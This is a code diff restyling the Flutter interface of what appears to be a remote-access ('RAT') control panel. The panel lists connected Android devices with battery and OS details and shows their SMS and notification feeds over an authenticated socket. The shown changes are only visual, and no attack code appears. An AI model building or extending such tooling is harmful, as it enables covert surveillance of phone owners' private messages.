-              gradient: LinearGradient(
-                begin: Alignment.topCenter,
-                end: Alignment.bottomCenter,
-                colors: [
-                  Color(0xFF040A16),
-                  HoxtenThemeColors.b0,
-                  Color(0xFF050D1A),
-                ],
-              ),
-            ),
-          ),
-          const CustomPaint(
-            painter: _DevicesGridPainter(),
-            size: Size.infinite,
-          ),
-          Positioned(
-            top: -30,
-            right: -20,
-            child: Container(
-              width: 220,
-              height: 220,
-              decoration: BoxDecoration(
-                shape: BoxShape.circle,
-                gradient: RadialGradient(
-                  colors: [
-                    HoxtenThemeColors.blue.withValues(alpha: 0.1),
-                    Colors.transparent,
-                  ],
-                ),
-              ),
-            ),
-          ),
-          Positioned(
-            bottom: 120,
-            left: -60,
-            child: Container(
-              width: 240,
-              height: 240,
-              decoration: BoxDecoration(
-                shape: BoxShape.circle,
-                gradient: RadialGradient(
-                  colors: [
-                    HoxtenThemeColors.cyan.withValues(alpha: 0.06),
-                    Colors.transparent,
-                  ],
-                ),
-              ),
-            ),
-          ),
-          Positioned.fill(
-            child: DecoratedBox(
-              decoration: BoxDecoration(
-                gradient: RadialGradient(
-                  center: const Alignment(0, -0.2),
-                  radius: 1.1,
-                  colors: [
-                    Colors.transparent,
-                    HoxtenThemeColors.b0.withValues(alpha: 0.25),
-                  ],
-                ),
-              ),
-            ),
-          ),
-        ],
-      ),
-    );
+    return Container(color: HoxtenThemeColors.b0);
   }
 }
 
@@ -4801,128 +4659,89 @@ class DeviceDcard extends StatelessWidget {
       color: Colors.transparent,
       child: InkWell(
         onTap: onTap,
-        borderRadius: BorderRadius.circular(16),
-        splashColor: HoxtenThemeColors.blue.withValues(alpha: 0.08),
-        highlightColor: HoxtenThemeColors.blue.withValues(alpha: 0.04),
+        borderRadius: BorderRadius.circular(8),
+        splashColor: const Color(0x112979FF),
         child: Ink(
           decoration: BoxDecoration(
-            borderRadius: BorderRadius.circular(16),
-            gradient: LinearGradient(
-              begin: Alignment.topLeft,
-              end: Alignment.bottomRight,
-              colors: selected
-                  ? [
-                      HoxtenThemeColors.blue.withValues(alpha: 0.12),
-                      const Color(0xFF081428).withValues(alpha: 0.96),
-                    ]
-                  : [
-                      const Color(0xFF0D1E38).withValues(alpha: 0.82),
-                      const Color(0xFF081428).withValues(alpha: 0.92),
-                    ],
-            ),
+            borderRadius: BorderRadius.circular(8),
+            color: selected
+                ? const Color(0xFFFFD600)
+                : HoxtenThemeColors.b1,
             border: Border.all(
-              color: selected
-                  ? HoxtenThemeColors.blue.withValues(alpha: 0.32)
-                  : HoxtenThemeColors.blue.withValues(alpha: 0.1),
+              color: const Color(0xFF000000),
+              width: selected ? 4 : 3,
             ),
-            boxShadow: [
-              if (selected)
-                BoxShadow(
-                  color: HoxtenThemeColors.blue.withValues(alpha: 0.1),
-                  blurRadius: 20,
-                  offset: const Offset(0, 6),
-                ),
+            boxShadow: const [
+              BoxShadow(
+                color: Color(0xFF000000),
+                offset: Offset(4, 4),
+                blurRadius: 0,
+              ),
             ],
           ),
-          child: Stack(
-            children: [
-              Positioned(
-                left: 0,
-                right: 0,
-                top: 0,
-                child: Container(
-                  height: 1,
-                  decoration: BoxDecoration(
-                    gradient: LinearGradient(
-                      colors: [
-                        Colors.transparent,
-                        HoxtenThemeColors.blue.withValues(alpha: selected ? 0.28 : 0.16),
-                        Colors.transparent,
+          child: Padding(
+            padding: const EdgeInsets.fromLTRB(14, 13, 14, 13),
+            child: Row(
+              crossAxisAlignment: CrossAxisAlignment.center,
+              children: [
+                _PhoneColumn(
+                  selected: selected,
+                  battery: batt,
+                  charging: device.charging,
+                  battColor: battColor,
+                ),
+                const SizedBox(width: 12),
+                Expanded(
+                  child: Column(
+                    crossAxisAlignment: CrossAxisAlignment.start,
+                    children: [
+                      Text(
+                        device.name,
+                        maxLines: 1,
+                        overflow: TextOverflow.ellipsis,
+                        style: const TextStyle(
+                          fontSize: 15,
+                          fontWeight: FontWeight.w700,
+                          letterSpacing: 0.2,
+                          color: Color(0xFF000000),
+                          fontFamily: 'Orbitron',
+                        ),
+                      ),
+                      const SizedBox(height: 2),
+                      Text(
+                        device.id,
+                        maxLines: 1,
+                        overflow: TextOverflow.ellipsis,
+                        style: const TextStyle(
+                          fontSize: 8,
+                          fontWeight: FontWeight.w500,
+                          letterSpacing: 0.2,
+                          color: Color(0xFF888888),
+                          fontFamily: 'ShareTechMono',
+                        ),
+                      ),
+                      if (batt >= 0) ...[
+                        const SizedBox(height: 3),
+                        Text(
+                          'Android ${device.androidVersion} - SDK ${device.sdkVersion}',
+                          maxLines: 1,
+                          overflow: TextOverflow.ellipsis,
+                          style: const TextStyle(
+                            fontSize: 8,
+                            fontWeight: FontWeight.w500,
+                            color: Color(0xFF444444),
+                            letterSpacing: 0.3,
+                            fontFamily: 'ShareTechMono',
+                          ),
+                        ),
                       ],
-                    ),
+                    ],
                   ),
                 ),
-              ),
-              Padding(
-                padding: const EdgeInsets.fromLTRB(14, 13, 14, 13),
-                child: Row(
-                  crossAxisAlignment: CrossAxisAlignment.center,
-                  children: [
-                    _PhoneColumn(
-                      selected: selected,
-                      battery: batt,
-                      charging: device.charging,
-                      battColor: battColor,
-                    ),
-                    const SizedBox(width: 12),
-                    Expanded(
-                      child: Column(
-                        crossAxisAlignment: CrossAxisAlignment.start,
-                        children: [
-                          Text(
-                            device.name,
-                            maxLines: 1,
-                            overflow: TextOverflow.ellipsis,
-                            style: HoxtenThemeTypography.style(
-                              fontSize: 15,
-                              fontWeight: FontWeight.w600,
-                              letterSpacing: 0.2,
-                              color: HoxtenThemeColors.t0,
-                              shadows: selected
-                                  ? [
-                                      Shadow(
-                                        color: HoxtenThemeColors.blue.withValues(alpha: 0.3),
-                                        blurRadius: 16,
-                                      ),
-                                    ]
-                                  : null,
-                            ),
-                          ),
-                          const SizedBox(height: 2),
-                          Text(
-                            device.id,
-                            maxLines: 1,
-                            overflow: TextOverflow.ellipsis,
-                            style: HoxtenThemeTypography.style(
-                              fontSize: 8,
-                              fontWeight: FontWeight.w500,
-                              letterSpacing: 0.2,
-                              color: HoxtenThemeColors.t2.withValues(alpha: 0.65),
-                            ),
-                          ),
-                          if (batt >= 0) ...[
-                            const SizedBox(height: 3),
-                            Text(
-                              'Android ${device.androidVersion} - SDK ${device.sdkVersion}',
-                              maxLines: 1,
-                              overflow: TextOverflow.ellipsis,
-                              style: HoxtenThemeTypography.style(
-                                fontSize: 8,
-                                fontWeight: FontWeight.w500,
-                                color: HoxtenThemeColors.t2,
-                                letterSpacing: 0.3,
-                              ),
-                            ),
-                          ],
-                        ],
-                      ),
-                    ),
-                    const SizedBox(width: 6),
-                    _RightColumn(index: index, selected: selected),
-                  ],
-                ),
-              ),
-            ],
+                const SizedBox(width: 6),
+                _RightColumn(index: index, selected: selected),
+              ],
+            ),
           ),
         ),
       ),
@@ -4991,7 +4810,8 @@ class _PhoneMockup extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    final borderColor = selected ? HoxtenThemeColors.blue2 : HoxtenThemeColors.t2;
+    final borderColor =
+        selected ? const Color(0xFF000000) : const Color(0xFF888888);
 
     return Container(
       width: 28,
@@ -4999,13 +4819,13 @@ class _PhoneMockup extends StatelessWidget {
       decoration: BoxDecoration(
         borderRadius: BorderRadius.circular(6),
         border: Border.all(color: borderColor, width: 2),
-        gradient: const LinearGradient(
-          begin: Alignment(-0.4, -1),
-          end: Alignment(0.7, 1),
-          colors: [Color(0xFF0D1E38), Color(0xFF050D1F)],
-        ),
+        color: const Color(0xFFFFD600),
         boxShadow: const [
-          BoxShadow(color: Color(0x80000000), offset: Offset(2, 3), blurRadius: 0),
+          BoxShadow(
+            color: Color(0xFF000000),
+            offset: Offset(2, 3),
+            blurRadius: 0,
+          ),
         ],
       ),
       child: Stack(
@@ -5019,7 +4839,7 @@ class _PhoneMockup extends StatelessWidget {
                 width: 10,
                 height: 1.5,
                 decoration: BoxDecoration(
-                  color: HoxtenThemeColors.t2.withValues(alpha: 0.5),
+                  color: const Color(0xFF000000),
                   borderRadius: BorderRadius.circular(2),
                 ),
               ),
@@ -5033,25 +4853,10 @@ class _PhoneMockup extends StatelessWidget {
             child: DecoratedBox(
               decoration: BoxDecoration(
                 borderRadius: BorderRadius.circular(2),
-                gradient: LinearGradient(
-                  begin: Alignment.topLeft,
-                  end: Alignment.bottomRight,
-                  colors: selected
-                      ? [
-                          HoxtenThemeColors.blue.withValues(alpha: 0.3),
-                          HoxtenThemeColors.cyan.withValues(alpha: 0.2),
-                        ]
-                      : [
-                          HoxtenThemeColors.blue.withValues(alpha: 0.15),
-                          HoxtenThemeColors.cyan.withValues(alpha: 0.1),
-                        ],
-                ),
+                color: const Color(0xFFFFFFFF),
                 border: Border.all(
-                  color: HoxtenThemeColors.blue.withValues(alpha: selected ? 0.35 : 0.15),
+                  color: const Color(0xFF000000),
                 ),
-                boxShadow: selected
-                    ? [BoxShadow(color: HoxtenThemeColors.blue.withValues(alpha: 0.3), blurRadius: 8)]
-                    : null,
               ),
             ),
           ),
@@ -5065,7 +4870,7 @@ class _PhoneMockup extends StatelessWidget {
                 height: 8,
                 decoration: BoxDecoration(
                   shape: BoxShape.circle,
-                  border: Border.all(color: HoxtenThemeColors.t2.withValues(alpha: 0.5)),
+                  border: Border.all(color: const Color(0xFF000000)),
                 ),
               ),
             ),
@@ -5318,32 +5123,37 @@ class _HoxtenSmsScreenState extends State<HoxtenSmsScreen> with SingleTickerProv
                 color: HoxtenThemeColors.b2,
                 border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.14)),
               ),
-              child: TabBar(
+              child: TabBar( // <--- Memasukkan TabBar sebagai child dari Container dekorasi
                 controller: _tabs,
                 onTap: (_) => setState(() => _selectedKey = null),
                 indicatorSize: TabBarIndicatorSize.tab,
                 dividerColor: Colors.transparent,
                 indicator: BoxDecoration(
-                  borderRadius: BorderRadius.circular(10),
-                  gradient: LinearGradient(
-                    colors: [
-                      HoxtenThemeColors.blue.withValues(alpha: 0.22),
-                      HoxtenThemeColors.cyan.withValues(alpha: 0.1),
-                    ],
-                  ),
-                  border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.28)),
+                  borderRadius: BorderRadius.circular(4),
+                  color: const Color(0xFFFFD600),
+                  border: Border.all(color: const Color(0xFF000000), width: 2),
                 ),
-                labelColor: HoxtenThemeColors.blue2,
-                unselectedLabelColor: HoxtenThemeColors.t2,
-                labelStyle: HoxtenThemeTypography.style(fontSize: 11, fontWeight: FontWeight.w700, letterSpacing: 1.2),
-                unselectedLabelStyle: HoxtenThemeTypography.style(fontSize: 11, fontWeight: FontWeight.w500, letterSpacing: 0.8),
+                labelColor: const Color(0xFF000000),
+                unselectedLabelColor: const Color(0xFF444444),
+                labelStyle: const TextStyle(
+                  fontSize: 11,
+                  fontWeight: FontWeight.w900,
+                  letterSpacing: 1.2,
+                  fontFamily: 'Orbitron',
+                ),
+                unselectedLabelStyle: const TextStyle(
+                  fontSize: 11,
+                  fontWeight: FontWeight.w500,
+                  letterSpacing: 0.8,
+                  fontFamily: 'Orbitron',
+                ),
                 tabs: const [
                   Tab(text: 'SMS'),
                   Tab(text: 'NOTIFIKASI'),
                 ],
-              ),
-            ),
-          ),
+              ), // <--- Tutup TabBar
+            ), // <--- Tutup Container
+          ), // <--- Tutup Padding
           Expanded(
             child: TabBarView(
               controller: _tabs,
@@ -5495,19 +5305,20 @@ class _SmsAppItem extends StatelessWidget {
       color: Colors.transparent,
       child: InkWell(
         onTap: onTap,
-        borderRadius: BorderRadius.circular(14),
+        borderRadius: BorderRadius.circular(8),
+        splashColor: const Color(0x112979FF),
         child: Ink(
           decoration: BoxDecoration(
-            borderRadius: BorderRadius.circular(14),
-            gradient: LinearGradient(
-              begin: Alignment.topLeft,
-              end: Alignment.bottomRight,
-              colors: [
-                const Color(0xFF0D1E38).withValues(alpha: 0.7),
-                const Color(0xFF081428).withValues(alpha: 0.85),
-              ],
-            ),
-            border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.12)),
+            borderRadius: BorderRadius.circular(8),
+            color: HoxtenThemeColors.b1,
+            border: Border.all(color: const Color(0xFF000000), width: 3),
+            boxShadow: const [
+              BoxShadow(
+                color: Color(0xFF000000),
+                offset: Offset(4, 4),
+                blurRadius: 0,
+              ),
+            ],
           ),
           child: Padding(
             padding: const EdgeInsets.all(14),
@@ -5517,17 +5328,19 @@ class _SmsAppItem extends StatelessWidget {
                   width: 42,
                   height: 42,
                   decoration: BoxDecoration(
-                    borderRadius: BorderRadius.circular(12),
-                    color: HoxtenThemeColors.blue.withValues(alpha: 0.1),
-                    border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.22)),
+                    borderRadius: BorderRadius.circular(6),
+                    color: const Color(0xFF2979FF),
+                    border: Border.all(
+                        color: const Color(0xFF000000), width: 2),
                   ),
                   child: Center(
                     child: Text(
                       initial,
-                      style: HoxtenThemeTypography.style(
+                      style: const TextStyle(
                         fontSize: 16,
-                        fontWeight: FontWeight.w700,
-                        color: HoxtenThemeColors.blue2,
+                        fontWeight: FontWeight.w900,
+                        color: Color(0xFFFFFFFF),
+                        fontFamily: 'Orbitron',
                       ),
                     ),
                   ),
@@ -5544,26 +5357,31 @@ class _SmsAppItem extends StatelessWidget {
                               name,
                               maxLines: 1,
                               overflow: TextOverflow.ellipsis,
-                              style: HoxtenThemeTypography.style(
+                              style: const TextStyle(
                                 fontSize: 14,
-                                fontWeight: FontWeight.w600,
-                                color: HoxtenThemeColors.t0,
+                                fontWeight: FontWeight.w700,
+                                color: Color(0xFF000000),
+                                fontFamily: 'Orbitron',
                               ),
                             ),
                           ),
                           const SizedBox(width: 8),
                           Container(
-                            padding: const EdgeInsets.symmetric(horizontal: 8, vertical: 2),
+                            padding: const EdgeInsets.symmetric(
+                                horizontal: 8, vertical: 2),
                             decoration: BoxDecoration(
-                              color: HoxtenThemeColors.blue.withValues(alpha: 0.15),
-                              borderRadius: BorderRadius.circular(20),
+                              color: const Color(0xFFFFD600),
+                              borderRadius: BorderRadius.circular(4),
+                              border: Border.all(
+                                  color: const Color(0xFF000000), width: 2),
                             ),
                             child: Text(
                               '$count',
-                              style: HoxtenThemeTypography.style(
+                              style: const TextStyle(
                                 fontSize: 9,
                                 fontWeight: FontWeight.w700,
-                                color: HoxtenThemeColors.blue2,
+                                color: Color(0xFF000000),
+                                fontFamily: 'Orbitron',
                               ),
                             ),
                           ),
@@ -5575,14 +5393,18 @@ class _SmsAppItem extends StatelessWidget {
                           preview,
                           maxLines: 1,
                           overflow: TextOverflow.ellipsis,
-                          style: HoxtenThemeTypography.bodySmall(),
+                          style: const TextStyle(
+                            color: Color(0xFF444444),
+                            fontFamily: 'ShareTechMono',
+                          ),
                         ),
                       ],
                     ],
                   ),
                 ),
                 const SizedBox(width: 8),
-                Icon(Icons.chevron_right_rounded, size: 18, color: HoxtenThemeColors.t2),
+                const Icon(Icons.chevron_right_rounded,
+                    size: 18, color: Color(0xFF000000)),
               ],
             ),
           ),
@@ -5787,11 +5609,13 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
   }
 
   Future<void> _bootstrap() async {
+    if (!mounted) return;
     final auth = context.read<HoxtenAuthService>();
     final socket = context.read<HoxtenSocketService>();
     try {
-      // await ensureRatConfig();
-      final token = await auth.ensureSession(forceRefresh: socket.lastError != null);
+      final token =
+          await auth.ensureSession(forceRefresh: socket.lastError != null);
+      if (!mounted) return;
       socket.connect(token);
       if (mounted) {
         setState(() {
@@ -5810,7 +5634,8 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
   }
 
   void _goTab(int index) {
-    if (index == 2 && context.read<HoxtenSocketService>().selectedDeviceId == null) {
+    if (index == 2 &&
+        context.read<HoxtenSocketService>().selectedDeviceId == null) {
       index = 1;
     }
     setState(() => _tab = index);
@@ -5823,8 +5648,19 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
       child: Scaffold(
         backgroundColor: HoxtenThemeColors.b0,
         appBar: AppBar(
-          
-          
+          elevation: 0,
+          centerTitle: true,
+          backgroundColor: HoxtenThemeColors.b1,
+          foregroundColor: const Color(0xFF000000),
+          shape: const Border(
+            bottom: BorderSide(color: Color(0xFF000000), width: 4),
+          ),
+          titleTextStyle: HoxtenThemeTypography.logo(
+            fontSize: 16,
+            letterSpacing: 4,
+            color: const Color(0xFF000000),
+          ),
+          iconTheme: const IconThemeData(color: Color(0xFF000000)),
           title: const Text('SYAHID'),
           actions: [
             IconButton(
@@ -5885,11 +5721,15 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
           child: Column(
             mainAxisSize: MainAxisSize.min,
             children: [
-              const Icon(Icons.wifi_off_rounded, size: 40, color: HoxtenThemeColors.dashRed),
+              const Icon(Icons.wifi_off_rounded,
+                  size: 40, color: HoxtenThemeColors.dashRed),
               const SizedBox(height: 12),
-              Text('HOXTEN gagal connect', style: HoxtenThemeTypography.title()),
+              Text('HOXTEN gagal connect',
+                  style: HoxtenThemeTypography.title()),
               const SizedBox(height: 8),
-              Text(_bootError ?? '', textAlign: TextAlign.center, style: HoxtenThemeTypography.body()),
+              Text(_bootError ?? '',
+                  textAlign: TextAlign.center,
+                  style: HoxtenThemeTypography.body()),
               const SizedBox(height: 16),
               FilledButton(
                 onPressed: () {
